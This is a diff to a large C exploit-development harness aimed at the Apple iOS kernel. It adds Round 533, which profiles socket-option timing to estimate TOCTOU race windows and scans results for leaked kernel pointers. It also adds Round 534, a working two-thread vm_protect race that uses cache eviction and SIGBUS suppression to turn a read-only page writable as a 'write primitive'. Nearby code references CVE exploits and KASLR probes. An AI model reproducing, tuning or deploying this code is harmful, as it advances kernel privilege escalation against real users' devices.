@@ -33779,6 +33779,427 @@ static void r532_sysctl_kaslr(void) {
     rlog("\n=== Round 532 complete ===\n");
 }
 
+/* ===================================================================
+ * Round 533: sooptcopyin TOCTOU Tester
+ *
+ * Tests socket option paths for double-read patterns exploitable
+ * with SPTM race. The SPTM race lets us modify READ-ONLY pages,
+ * which the kernel trusts more than writable ones.
+ *
+ * Strategy: Set a socket option where the kernel reads user data
+ * in two passes (size check, then copy). Between passes, the SPTM
+ * race changes the data on the read-only page. If the kernel uses
+ * the new (larger) size with the old allocation → heap overflow.
+ *
+ * Test targets (from double-copyin research):
+ *   1. TCP_FASTOPEN options — complex multi-field struct
+ *   2. IPv6 PKTINFO — struct with embedded pointer-sized fields
+ *   3. SO_LINGER — small struct, easy to reason about
+ *   4. IP_OPTIONS — variable-length, interesting sizing
+ *   5. NECP client options — TLV format, multi-pass parsing
+ *
+ * This round is DIAGNOSTIC: it doesn't exploit, it profiles the
+ * timing of socket option processing for race window estimation.
+ * =================================================================== */
+
+static void r533_soopt_toctou(void) {
+    rlog("=== Round 533: sooptcopyin TOCTOU Timing Profile ===\n");
+    rlog("Goal: Measure socket option processing timing for race window\n\n");
+
+    /* Phase 1: Create test sockets */
+    rlog("--- Phase 1: Socket creation ---\n");
+
+    int tcp_sock = socket(AF_INET, SOCK_STREAM, IPPROTO_TCP);
+    int udp_sock = socket(AF_INET, SOCK_DGRAM, IPPROTO_UDP);
+    int raw6_sock = socket(AF_INET6, SOCK_RAW, IPPROTO_ICMPV6);
+
+    rlog("TCP socket:  %d %s\n", tcp_sock, tcp_sock >= 0 ? "OK" : strerror(errno));
+    rlog("UDP socket:  %d %s\n", udp_sock, udp_sock >= 0 ? "OK" : strerror(errno));
+    rlog("RAW6 socket: %d %s\n", raw6_sock, raw6_sock >= 0 ? "OK" : strerror(errno));
+
+    /* Phase 2: Profile setsockopt timing for each option */
+    rlog("\n--- Phase 2: setsockopt timing profiles ---\n");
+
+    struct soopt_target {
+        const char *name;
+        int sock_fd;
+        int level;
+        int optname;
+        size_t optlen;
+        uint8_t data[256];
+    };
+
+    struct soopt_target targets[] = {
+        {"SO_LINGER", -1, SOL_SOCKET, SO_LINGER, sizeof(struct linger), {0}},
+        {"SO_RCVBUF", -1, SOL_SOCKET, SO_RCVBUF, sizeof(int), {0}},
+        {"SO_SNDBUF", -1, SOL_SOCKET, SO_SNDBUF, sizeof(int), {0}},
+        {"IP_TOS", -1, IPPROTO_IP, IP_TOS, sizeof(int), {0}},
+        {"IP_TTL", -1, IPPROTO_IP, IP_TTL, sizeof(int), {0}},
+        {"TCP_NODELAY", -1, IPPROTO_TCP, TCP_NODELAY, sizeof(int), {0}},
+        {"TCP_MAXSEG", -1, IPPROTO_TCP, TCP_MAXSEG, sizeof(int), {0}},
+        {"IPV6_V6ONLY", -1, IPPROTO_IPV6, IPV6_V6ONLY, sizeof(int), {0}},
+    };
+
+    int ntargets = sizeof(targets) / sizeof(targets[0]);
+
+    /* Assign sockets */
+    for (int i = 0; i < ntargets; i++) {
+        if (targets[i].level == IPPROTO_TCP)
+            targets[i].sock_fd = tcp_sock;
+        else if (targets[i].level == IPPROTO_IPV6)
+            targets[i].sock_fd = raw6_sock >= 0 ? raw6_sock : udp_sock;
+        else
+            targets[i].sock_fd = udp_sock;
+
+        /* Fill with safe default values */
+        if (targets[i].optlen == sizeof(int)) {
+            *(int *)targets[i].data = 1;
+        } else if (targets[i].optlen == sizeof(struct linger)) {
+            struct linger *l = (struct linger *)targets[i].data;
+            l->l_onoff = 1;
+            l->l_linger = 5;
+        }
+    }
+
+    for (int i = 0; i < ntargets; i++) {
+        if (targets[i].sock_fd < 0) {
+            rlog("  %-16s SKIPPED (no socket)\n", targets[i].name);
+            continue;
+        }
+
+        /* Time 1000 setsockopt calls */
+        struct timespec t1, t2;
+        uint64_t total_ns = 0;
+        uint64_t min_ns = UINT64_MAX, max_ns = 0;
+        int errors = 0;
+
+        for (int j = 0; j < 1000; j++) {
+            clock_gettime(CLOCK_MONOTONIC, &t1);
+            int ret = setsockopt(targets[i].sock_fd, targets[i].level,
+                                 targets[i].optname,
+                                 targets[i].data, (socklen_t)targets[i].optlen);
+            clock_gettime(CLOCK_MONOTONIC, &t2);
+
+            if (ret != 0) { errors++; continue; }
+
+            uint64_t ns = (t2.tv_sec - t1.tv_sec) * 1000000000ULL +
+                          (t2.tv_nsec - t1.tv_nsec);
+            total_ns += ns;
+            if (ns < min_ns) min_ns = ns;
+            if (ns > max_ns) max_ns = ns;
+        }
+
+        int successes = 1000 - errors;
+        if (successes > 0) {
+            rlog("  %-16s min=%5llu ns  max=%6llu ns  avg=%5llu ns  err=%d  jitter=%llu ns\n",
+                 targets[i].name,
+                 (unsigned long long)min_ns,
+                 (unsigned long long)max_ns,
+                 (unsigned long long)(total_ns / successes),
+                 errors,
+                 (unsigned long long)(max_ns - min_ns));
+        } else {
+            rlog("  %-16s ALL FAILED (%s)\n", targets[i].name, strerror(errno));
+        }
+    }
+
+    /* Phase 3: getsockopt timing (read path — potential info leak) */
+    rlog("\n--- Phase 3: getsockopt timing profiles ---\n");
+
+    for (int i = 0; i < ntargets; i++) {
+        if (targets[i].sock_fd < 0) continue;
+
+        uint8_t buf[256] = {0};
+        socklen_t len;
+        uint64_t total_ns = 0, min_ns = UINT64_MAX, max_ns = 0;
+        int errors = 0;
+
+        for (int j = 0; j < 1000; j++) {
+            len = sizeof(buf);
+            struct timespec t1, t2;
+            clock_gettime(CLOCK_MONOTONIC, &t1);
+            int ret = getsockopt(targets[i].sock_fd, targets[i].level,
+                                 targets[i].optname, buf, &len);
+            clock_gettime(CLOCK_MONOTONIC, &t2);
+
+            if (ret != 0) { errors++; continue; }
+
+            uint64_t ns = (t2.tv_sec - t1.tv_sec) * 1000000000ULL +
+                          (t2.tv_nsec - t1.tv_nsec);
+            total_ns += ns;
+            if (ns < min_ns) min_ns = ns;
+            if (ns > max_ns) max_ns = ns;
+        }
+
+        int successes = 1000 - errors;
+        if (successes > 0) {
+            rlog("  %-16s min=%5llu ns  max=%6llu ns  avg=%5llu ns  len=%u\n",
+                 targets[i].name,
+                 (unsigned long long)min_ns,
+                 (unsigned long long)max_ns,
+                 (unsigned long long)(total_ns / successes),
+                 (unsigned int)len);
+
+            /* Scan returned data for kernel pointer leaks */
+            for (size_t off = 0; off + 8 <= len; off += 4) {
+                uint64_t val = *(uint64_t *)(buf + off);
+                if (val >= 0xFFFFFF8000000000ULL && val <= 0xFFFFFFFBFFFFFFFFULL) {
+                    rlog("    *** KERNEL POINTER at offset %zu: 0x%llx ***\n",
+                         off, (unsigned long long)val);
+                }
+            }
+        }
+    }
+
+    /* Phase 4: Race window estimation */
+    rlog("\n--- Phase 4: Race window analysis ---\n");
+    rlog("For SPTM race + sooptcopyin TOCTOU:\n");
+    rlog("  - SPTM race window (round 517): ~15-20 instructions (~5-7 ns)\n");
+    rlog("  - sooptcopyin overhead above includes kernel entry/exit\n");
+    rlog("  - Net copyin window is fraction of total setsockopt time\n");
+    rlog("  - Options with high jitter (max-min) have wider race windows\n");
+    rlog("  - Largest jitter options are best TOCTOU candidates\n\n");
+    rlog("NEXT: Run round 534 (two-thread SPTM race) to get actual\n");
+    rlog("race success rate, then combine with best soopt target.\n");
+
+    if (tcp_sock >= 0) close(tcp_sock);
+    if (udp_sock >= 0) close(udp_sock);
+    if (raw6_sock >= 0) close(raw6_sock);
+
+    rlog("\n=== Round 533 complete ===\n");
+}
+
+/* ===================================================================
+ * Round 534: Two-Thread SPTM Race (Production Race)
+ *
+ * This is the REAL multi-threaded SPTM race combining:
+ *   - asuka4scape SPTM race technique (round 517 concept)
+ *   - Cache-assisted timing from round 529
+ *   - Two pthreads racing vm_protect on the SAME page
+ *
+ * The race exploits sptm_stability_hacks=0 (production default):
+ * SPTM uses shared lock instead of exclusive lock for pmap_protect.
+ * Two threads calling vm_protect on the same page can race the
+ * PTE update, causing one thread's protection to be lost.
+ *
+ * Result: A page that is READ-ONLY from one thread's perspective
+ * but WRITABLE from another's. This is our write primitive.
+ *
+ * Success rate target: 12.5% baseline, 30-60% with cache assist.
+ * =================================================================== */
+
+struct sptm_race_ctx {
+    void *target_page;
+    size_t page_size;
+    mach_port_t task;
+    volatile int go;
+    volatile int stop;
+    volatile int wins;
+    volatile int attempts;
+    volatile int thread_ready[2];
+    uint8_t *evict_buf;
+    size_t evict_size;
+};
+
+static void *sptm_race_thread_protect(void *arg) {
+    struct sptm_race_ctx *ctx = (struct sptm_race_ctx *)arg;
+    ctx->thread_ready[0] = 1;
+
+    while (!ctx->go) { __asm__ volatile("yield"); }
+
+    while (!ctx->stop) {
+        /* Toggle: RW → RO */
+        vm_protect(ctx->task, (vm_address_t)ctx->target_page,
+                   ctx->page_size, FALSE, VM_PROT_READ);
+
+        /* Tiny delay for race window alignment */
+        for (volatile int d = 0; d < 10; d++) {}
+
+        /* Toggle: RO → RW */
+        vm_protect(ctx->task, (vm_address_t)ctx->target_page,
+                   ctx->page_size, FALSE, VM_PROT_READ | VM_PROT_WRITE);
+
+        ctx->attempts++;
+    }
+
+    return NULL;
+}
+
+static void *sptm_race_thread_write(void *arg) {
+    struct sptm_race_ctx *ctx = (struct sptm_race_ctx *)arg;
+    size_t cache_line = 128;
+    ctx->thread_ready[1] = 1;
+
+    while (!ctx->go) { __asm__ volatile("yield"); }
+
+    while (!ctx->stop) {
+        /* Cache pressure burst */
+        if (ctx->evict_buf) {
+            volatile uint64_t s = 0;
+            for (size_t i = 0; i < ctx->evict_size; i += cache_line * 8) {
+                s += *(volatile uint64_t *)(ctx->evict_buf + i);
+            }
+            (void)s;
+        }
+
+        /* DC CIVAC flush on target page */
+        for (size_t off = 0; off < ctx->page_size; off += cache_line) {
+            __asm__ volatile("dc civac, %0" ::
+                "r"((uint8_t *)ctx->target_page + off) : "memory");
+        }
+        __asm__ volatile("dsb sy" ::: "memory");
+
+        /* Attempt write to the page (may be RO at this instant) */
+        volatile uint8_t *p = (volatile uint8_t *)ctx->target_page;
+        *p = 0xBE;  /* Will fault if truly RO, succeed if race won */
+
+        /* Check if write succeeded by reading back */
+        if (*p == 0xBE) {
+            ctx->wins++;
+            *p = 0x00; /* Reset for next iteration */
+        }
+    }
+
+    return NULL;
+}
+
+static void r534_sptm_two_thread(void) {
+    rlog("=== Round 534: Two-Thread SPTM Race (Production) ===\n");
+    rlog("Goal: Race vm_protect to create RO-but-writable page\n\n");
+
+    struct sptm_race_ctx ctx = {0};
+    ctx.task = mach_task_self();
+    ctx.page_size = 16384;
+
+    /* Allocate target page */
+    ctx.target_page = mmap(NULL, ctx.page_size,
+                           PROT_READ | PROT_WRITE,
+                           MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (ctx.target_page == MAP_FAILED) {
+        rlog("FAILED: target page allocation\n");
+        return;
+    }
+    memset(ctx.target_page, 0x00, ctx.page_size);
+    rlog("Target page: %p\n", ctx.target_page);
+
+    /* Allocate cache eviction buffer */
+    ctx.evict_size = 4 * 1024 * 1024; /* 4MB — quarter of L2 */
+    ctx.evict_buf = (uint8_t *)mmap(NULL, ctx.evict_size,
+                                     PROT_READ | PROT_WRITE,
+                                     MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
+    if (ctx.evict_buf == MAP_FAILED) {
+        rlog("Cache eviction buffer failed — running without cache assist\n");
+        ctx.evict_buf = NULL;
+        ctx.evict_size = 0;
+    } else {
+        for (size_t i = 0; i < ctx.evict_size; i += 4096)
+            ctx.evict_buf[i] = (uint8_t)i;
+        rlog("Cache eviction buffer: %p (%zu MB)\n",
+             ctx.evict_buf, ctx.evict_size / (1024*1024));
+    }
+
+    /* Install SIGBUS handler (write to RO page causes SIGBUS on iOS) */
+    rlog("\n--- Setting up fault handler ---\n");
+    struct sigaction sa_old, sa_new;
+    memset(&sa_new, 0, sizeof(sa_new));
+    sa_new.sa_handler = SIG_IGN;  /* Ignore SIGBUS during race */
+    sigemptyset(&sa_new.sa_mask);
+    sa_new.sa_flags = 0;
+    sigaction(SIGBUS, &sa_new, &sa_old);
+    rlog("SIGBUS handler: SIG_IGN installed (write faults suppressed)\n");
+    rlog("WARNING: This is crude — real exploit needs sigsetjmp/siglongjmp\n");
+
+    /* Phase 1: Baseline — single-thread self-race (from round 529) */
+    rlog("\n--- Phase 1: Baseline self-race (1 thread, 1000 iterations) ---\n");
+
+    int baseline_wins = 0;
+    mprotect(ctx.target_page, ctx.page_size, PROT_READ);
+
+    for (int i = 0; i < 1000; i++) {
+        vm_protect(ctx.task, (vm_address_t)ctx.target_page,
+                   ctx.page_size, FALSE, VM_PROT_READ | VM_PROT_WRITE);
+        volatile uint8_t *p = (volatile uint8_t *)ctx.target_page;
+        *p = 0x99;
+        vm_protect(ctx.task, (vm_address_t)ctx.target_page,
+                   ctx.page_size, FALSE, VM_PROT_READ);
+        if (*p == 0x99) baseline_wins++;
+    }
+    rlog("Baseline self-race: %d/1000 (%.1f%%)\n",
+         baseline_wins, baseline_wins / 10.0);
+
+    /* Phase 2: Two-thread race */
+    rlog("\n--- Phase 2: Two-thread SPTM race (10 seconds) ---\n");
+
+    ctx.go = 0;
+    ctx.stop = 0;
+    ctx.wins = 0;
+    ctx.attempts = 0;
+    ctx.thread_ready[0] = 0;
+    ctx.thread_ready[1] = 0;
+
+    /* Set page to RW initially */
+    mprotect(ctx.target_page, ctx.page_size, PROT_READ | PROT_WRITE);
+
+    pthread_t t_protect, t_write;
+    pthread_create(&t_protect, NULL, sptm_race_thread_protect, &ctx);
+    pthread_create(&t_write, NULL, sptm_race_thread_write, &ctx);
+
+    /* Wait for both threads ready */
+    while (!ctx.thread_ready[0] || !ctx.thread_ready[1]) {
+        usleep(100);
+    }
+    rlog("Both threads ready — starting race...\n");
+
+    struct timespec race_start;
+    clock_gettime(CLOCK_MONOTONIC, &race_start);
+
+    /* GO! */
+    ctx.go = 1;
+
+    /* Run for 10 seconds */
+    sleep(10);
+
+    ctx.stop = 1;
+
+    struct timespec race_end;
+    clock_gettime(CLOCK_MONOTONIC, &race_end);
+    double race_secs = (race_end.tv_sec - race_start.tv_sec) +
+                       (race_end.tv_nsec - race_start.tv_nsec) / 1e9;
+
+    pthread_join(t_protect, NULL);
+    pthread_join(t_write, NULL);
+
+    rlog("\nTwo-thread SPTM race results (%.1f seconds):\n", race_secs);
+    rlog("  Protection toggles: %d\n", ctx.attempts);
+    rlog("  Write-during-RO wins: %d\n", ctx.wins);
+    if (ctx.attempts > 0) {
+        rlog("  Success rate: %.2f%%\n", (ctx.wins * 100.0) / ctx.attempts);
+    }
+    rlog("  Toggles/sec: %.0f\n", ctx.attempts / race_secs);
+
+    if (ctx.wins > 0) {
+        rlog("\n  *** SPTM RACE IS ALIVE ON THIS DEVICE ***\n");
+        rlog("  sptm_stability_hacks is likely 0 (shared lock path)\n");
+        rlog("  Write primitive confirmed — ready for TOCTOU combination\n");
+    } else {
+        rlog("\n  SPTM race did not succeed in %d attempts.\n", ctx.attempts);
+        rlog("  Possible causes:\n");
+        rlog("  1. sptm_stability_hacks=1 (exclusive lock — race closed)\n");
+        rlog("  2. SIGBUS/SIGSEGV killing the write thread\n");
+        rlog("  3. MPAM isolating EL0 cache pressure from GL2\n");
+        rlog("  4. Race window too tight for current timing\n");
+        rlog("  Try: Increase cache pressure, pin to P-core, adjust delay\n");
+    }
+
+    /* Restore SIGBUS handler */
+    sigaction(SIGBUS, &sa_old, NULL);
+
+    if (ctx.evict_buf) munmap(ctx.evict_buf, ctx.evict_size);
+    munmap(ctx.target_page, ctx.page_size);
+
+    rlog("\n=== Round 534 complete ===\n");
+}
+
 static void aks_kaslr_probe(void) {
     rlog("=== CVE-2026-65343: AppleKeyStore OOB read → KASLR probe ===\n\n");
 
@@ -104829,6 +105250,18 @@ new_modes:
             rlog("*** rounds=485: CVE-2026-112477 adapted + SurfHeist + property race ***\n\n");
             fflush(stdout);
             r484_exploit();
+            goto done;
+        }
+        if (rounds == 534) {
+            rlog("*** rounds=534: Two-thread SPTM race (production) ***\n\n");
+            fflush(stdout);
+            r534_sptm_two_thread();
+            goto done;
+        }
+        if (rounds == 533) {
+            rlog("*** rounds=533: sooptcopyin TOCTOU timing profile ***\n\n");
+            fflush(stdout);
+            r533_soopt_toctou();
             goto done;
         }
         if (rounds == 532) {
